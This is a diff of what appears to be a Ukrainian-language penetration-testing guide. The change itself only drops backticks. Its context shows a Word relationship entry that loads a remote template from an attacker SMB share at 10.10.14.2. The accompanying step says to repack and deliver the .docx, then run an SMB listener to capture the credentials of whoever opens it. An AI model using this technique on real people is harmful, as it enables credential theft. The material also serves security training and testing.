@@ -216,7 +216,7 @@ Priority=9999
 <Relationship Id="rId1337" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="\\\\10.10.14.2\\share\\template.dotm" TargetMode="External" xmlns="http://schemas.openxmlformats.org/package/2006/relationships"/>
 ```
 
-3) Перепакуйте у `.docx` і передайте файл. Запустіть SMB-слухач для перехоплення облікових даних і дочекайтеся відкриття файла.
+3) Перепакуйте у .docx і передайте файл. Запустіть SMB-слухач для перехоплення облікових даних і дочекайтеся відкриття файла.
 
 ### Зовнішній об’єкт ODT для автентифікації SMB
 
